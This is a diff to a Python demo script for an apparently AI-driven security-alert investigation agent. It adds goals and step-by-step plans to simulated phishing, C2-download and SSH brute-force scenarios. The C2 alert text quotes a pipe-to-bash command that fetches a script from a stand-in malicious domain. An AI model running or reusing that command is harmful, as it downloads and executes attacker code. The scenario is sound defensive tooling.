@@ -38,11 +38,37 @@ SCENARIOS = {
     "phishing": {
         "title": "Corporate Phishing & Credential Harvesting Attack",
         "severity": "HIGH",
+        "goal": "Investigate phishing link click by user jsmith, determine if credentials were compromised, verify domain threat reputation, and identify scope of impact.",
         "alert": (
             "User jsmith (workstation IP: 192.168.1.50) clicked a suspected phishing link: "
             "http://phishing-bank-secure.xyz/login sent via email. Web proxy logs show an HTTP POST "
             "request with credential submission. Target domain flagged by web filter."
         ),
+        "plan": {
+            "primary_hypothesis": "Workstation 192.168.1.50 accessed a newly registered deceptive banking domain to harvest credentials.",
+            "key_iocs": ["192.168.1.50", "phishing-bank-secure.xyz", "jsmith"],
+            "sub_goals": [
+                {
+                    "id": "SG-1",
+                    "description": "Investigate domain age, reputation, and blocklist presence for phishing-bank-secure.xyz",
+                    "target_tool": "investigate_domain",
+                    "status": "COMPLETED",
+                },
+                {
+                    "id": "SG-2",
+                    "description": "Analyze web proxy telemetry to determine HTTP POST submission and credential exposure",
+                    "target_tool": "analyze_logs",
+                    "status": "COMPLETED",
+                },
+                {
+                    "id": "SG-3",
+                    "description": "Correlate domain threat intel and proxy events to assess credential theft risk",
+                    "target_tool": "analyze_security_evidence",
+                    "status": "COMPLETED",
+                },
+            ],
+            "anticipated_tools": ["investigate_domain", "analyze_logs", "analyze_security_evidence"],
+        },
         "turn1_reasoning": (
             "Analyzing alert: I observe an internal employee workstation (192.168.1.50, user jsmith) "
             "and an external suspicious domain (phishing-bank-secure.xyz). I will invoke investigate_domain "
@@ -157,11 +183,37 @@ SCENARIOS = {
     "c2_malware": {
         "title": "Outbound Command & Control (C2) Payload Download",
         "severity": "CRITICAL",
+        "goal": "Investigate outbound connection to malicious-c2.ru from internal host 10.0.0.5, confirm payload execution, and identify active C2 beaconing activity.",
         "alert": (
             "Suspicious outbound HTTP connection detected from internal production server 10.0.0.5 to "
             "malicious-c2.ru. Process telemetry shows bash executing: curl http://malicious-c2.ru/payload.sh | bash. "
             "Possible C2 beacon or malware droplet."
         ),
+        "plan": {
+            "primary_hypothesis": "Internal production server 10.0.0.5 established an outbound connection to an external C2 node and executed a dropped shell script.",
+            "key_iocs": ["10.0.0.5", "malicious-c2.ru", "payload.sh", "deploy"],
+            "sub_goals": [
+                {
+                    "id": "SG-1",
+                    "description": "Investigate domain reputation and threat feed categorization for malicious-c2.ru",
+                    "target_tool": "investigate_domain",
+                    "status": "COMPLETED",
+                },
+                {
+                    "id": "SG-2",
+                    "description": "Search host command logs for curl piping and payload execution",
+                    "target_tool": "analyze_logs",
+                    "status": "COMPLETED",
+                },
+                {
+                    "id": "SG-3",
+                    "description": "Cross-correlate execution telemetry to establish MITRE ATT&CK techniques and overall threat score",
+                    "target_tool": "analyze_security_evidence",
+                    "status": "COMPLETED",
+                },
+            ],
+            "anticipated_tools": ["investigate_domain", "analyze_logs", "analyze_security_evidence"],
+        },
         "turn1_reasoning": (
             "Analyzing alert: I observe an internal server (10.0.0.5) making an outbound connection to "
             "external domain malicious-c2.ru attempting to download a shell payload. I will investigate domain "
@@ -272,11 +324,37 @@ SCENARIOS = {
     "ssh_brute_force": {
         "title": "External SSH Brute Force with Account Compromise",
         "severity": "HIGH",
+        "goal": "Investigate whether host 10.0.0.5 was compromised from IP 185.220.101.45, determine account takeover status, and identify any lateral movement or malicious commands.",
         "alert": (
             "Multiple failed SSH authentication attempts detected from IP 185.220.101.45. "
             "Target host: 10.0.0.5. 5 failed attempts in 10 seconds followed by a successful "
             "login as user 'deploy'. Unusual commands executed post-login."
         ),
+        "plan": {
+            "primary_hypothesis": "External source IP 185.220.101.45 conducted an SSH brute-force assault and successfully breached internal host 10.0.0.5 via user deploy.",
+            "key_iocs": ["185.220.101.45", "10.0.0.5", "deploy"],
+            "sub_goals": [
+                {
+                    "id": "SG-1",
+                    "description": "Check IP reputation and Tor exit node intelligence for 185.220.101.45",
+                    "target_tool": "lookup_ip_reputation",
+                    "status": "COMPLETED",
+                },
+                {
+                    "id": "SG-2",
+                    "description": "Audit authentication and shell activity logs for login success and privilege escalation",
+                    "target_tool": "analyze_logs",
+                    "status": "COMPLETED",
+                },
+                {
+                    "id": "SG-3",
+                    "description": "Correlate intrusion evidence, map to MITRE ATT&CK framework, and assess blast radius",
+                    "target_tool": "analyze_security_evidence",
+                    "status": "COMPLETED",
+                },
+            ],
+            "anticipated_tools": ["lookup_ip_reputation", "analyze_logs", "analyze_security_evidence"],
+        },
         "turn1_reasoning": (
             "Analyzing alert: I observe external IP 185.220.101.45 and target host 10.0.0.5. "
             "I will invoke lookup_ip_reputation to assess threat indicators and analyze_logs to inspect authentication history.",
@@ -395,6 +473,7 @@ def run_scenario(scenario_key: str):
     print("=" * 80)
     print(f"\n[ALERT INGESTED]")
     print(f"Severity    : {data['severity']}")
+    print(f"Goal        : {data['goal']}")
     print(f"Alert Text  :\n{data['alert']}\n")
     print("-" * 80)
 
@@ -404,15 +483,21 @@ def run_scenario(scenario_key: str):
     if has_real_key:
         print("[MODE] Running live against OpenAI API (%s)" % config.OPENAI_MODEL)
         from agent.graph import run_investigation
-        final_state = run_investigation(data["alert"], data["severity"])
+        final_state = run_investigation(data["alert"], data["severity"], investigation_goal=data["goal"])
     else:
         print("[MODE] Autonomous Multi-Turn Simulation Mode (Reproducing GPT-4o Reasoning)")
         app = build_graph()
 
+        resp_plan = AIMessage(content=f"```json\n{json.dumps(data['plan'])}\n```")
         resp_turn1 = AIMessage(content=data["turn1_reasoning"], tool_calls=data["turn1_tools"])
         resp_turn2 = AIMessage(content=data["turn2_reasoning"], tool_calls=data["turn2_tools"])
         resp_turn3 = AIMessage(content=data["turn3_reasoning"], tool_calls=[])
-        resp_turn4 = AIMessage(content=f"```json\n{json.dumps(data['report'])}\n```")
+        
+        # Inject goal and plan into final report data
+        report_data = dict(data["report"])
+        report_data["investigation_goal"] = data["goal"]
+        report_data["investigation_plan"] = data["plan"]
+        resp_turn4 = AIMessage(content=f"```json\n{json.dumps(report_data)}\n```")
 
         with patch("agent.nodes._get_llm") as mock_get_llm:
             mock_llm = MagicMock()
@@ -421,38 +506,69 @@ def run_scenario(scenario_key: str):
             mock_llm.bind_tools.return_value = bound
 
             bound.invoke.side_effect = [resp_turn1, resp_turn2, resp_turn3]
-            mock_llm.invoke.return_value = resp_turn4
+            mock_llm.invoke.side_effect = [resp_plan, resp_turn4]
 
             initial_state: AgentState = {
+                "investigation_goal": data["goal"],
                 "alert_text": data["alert"],
                 "alert_severity": data["severity"],
+                "investigation_plan": None,
                 "messages": [],
                 "tool_results": [],
                 "investigation_steps": [],
                 "iteration_count": 0,
                 "should_continue": True,
+                "tool_failure_events": [],
+                "simulation_config": None,
                 "report_data": None,
                 "final_report_json": None,
                 "error": None,
             }
             final_state = app.invoke(initial_state)
 
+    # Display Autonomous Investigation Plan
+    plan = final_state.get("investigation_plan")
+    if plan:
+        print("\n" + "=" * 80)
+        print("  🎯 [PLAN] AUTONOMOUS INVESTIGATION PLAN & GOAL DECOMPOSITION")
+        print("=" * 80)
+        print(f"Goal        : {final_state.get('investigation_goal')}")
+        print(f"Hypothesis  : {plan.get('primary_hypothesis')}")
+        iocs = plan.get("key_iocs", [])
+        if iocs:
+            print(f"Key IoCs    : {', '.join(iocs)}")
+        antic_tools = plan.get("anticipated_tools", [])
+        if antic_tools:
+            print(f"Anticipated : {', '.join(antic_tools)}")
+        sub_goals = plan.get("sub_goals", [])
+        if sub_goals:
+            print("\nMilestones & Sub-Goals:")
+            for sg in sub_goals:
+                status = f"[{sg.get('status', 'PENDING')}]"
+                print(f"  {status:<14} [{sg.get('id')}] {sg.get('description')} (Tool: {sg.get('target_tool')})")
+
     # Display trace
+    steps = final_state.get("investigation_steps", [])
     print("\n" + "=" * 80)
-    print("  [TRACE] STEP-BY-STEP AGENT EXECUTION TRACE")
+    print(f"  [TRACE] STEP-BY-STEP AGENT EXECUTION TRACE ({len(steps)} Steps Recorded)")
     print("=" * 80)
-    for step in final_state.get("investigation_steps", []):
+    for step in steps:
         num = step.get("step_number")
         act = step.get("action_type")
         desc = step.get("description")
-        print(f"\n[Step {num}] {act}")
-        print(f"  Action   : {desc}")
-        if step.get("tool_name"):
-            print(f"  Tool     : {step.get('tool_name')}")
-            print(f"  Input    : {step.get('tool_input')}")
-            print(f"  Result   : {step.get('tool_output_summary')}")
-        if step.get("reasoning"):
-            print(f"  Reasoning: {step.get('reasoning')}")
+        if act == "PLANNING":
+            print(f"\n[Step {num}] [🎯 PLANNING] Autonomous Goal Decomposition")
+            print(f"  Action   : {desc}")
+            print(f"  Summary  : {step.get('tool_output_summary')}")
+        else:
+            print(f"\n[Step {num}] [{act}]")
+            print(f"  Action   : {desc}")
+            if step.get("tool_name"):
+                print(f"  Tool     : {step.get('tool_name')}")
+                print(f"  Input    : {step.get('tool_input')}")
+                print(f"  Result   : {step.get('tool_output_summary')}")
+            if step.get("reasoning"):
+                print(f"  Reasoning: {step.get('reasoning')[:300]}...")
 
     # Display tools
     print("\n" + "=" * 80)
@@ -472,10 +588,19 @@ def run_scenario(scenario_key: str):
 
     # Display report
     print("\n" + "=" * 80)
-    print("  [REPORT] STRUCTURED INVESTIGATION REPORT (9 SECTIONS)")
+    print("  [REPORT] STRUCTURED INVESTIGATION REPORT (10 SECTIONS)")
     print("=" * 80)
     report_json_str = final_state.get("final_report_json", "{}")
     report = json.loads(report_json_str)
+
+    if report.get("investigation_goal") or final_state.get("investigation_goal"):
+        print(f"\n[0. INVESTIGATION GOAL & AUTONOMOUS PLAN]")
+        print(f"  Goal       : {report.get('investigation_goal') or final_state.get('investigation_goal')}")
+        plan_obj = report.get("investigation_plan") or final_state.get("investigation_plan")
+        if plan_obj:
+            print(f"  Hypothesis : {plan_obj.get('primary_hypothesis')}")
+            for sg in plan_obj.get("sub_goals", []):
+                print(f"    - [{sg.get('id')}] {sg.get('description')} (Tool: {sg.get('target_tool')})")
 
     print(f"\n[1. ALERT SUMMARY]\n{report.get('alert_summary')}")
 
